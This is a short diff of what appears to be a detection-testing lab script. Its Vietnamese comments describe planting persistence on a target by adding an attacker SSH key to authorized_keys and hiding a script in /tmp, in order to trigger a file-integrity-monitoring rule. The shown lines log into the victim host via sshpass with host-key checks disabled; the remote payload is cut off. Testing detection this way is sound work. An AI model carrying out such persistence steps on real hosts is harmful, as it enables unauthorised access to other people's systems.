@@ -2,7 +2,7 @@
 # Cài cắm duy trì: thêm khóa SSH của attacker vào authorized_keys và thả script ẩn ở /tmp.
 # -> FIM mức cao (rule "Persistence - khóa SSH authorized_keys").
 source "$(dirname "$0")/common.sh"
-PASS="${VICTIM_PASSWORD:-Summer2026!}"
+need_victim_password
 banner "Cài cắm duy trì (SSH authorized_keys + /tmp) -> $TARGET"
 sshpass -p "$PASS" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
   "victim@$TARGET" 'bash -s' <<'REMOTE'
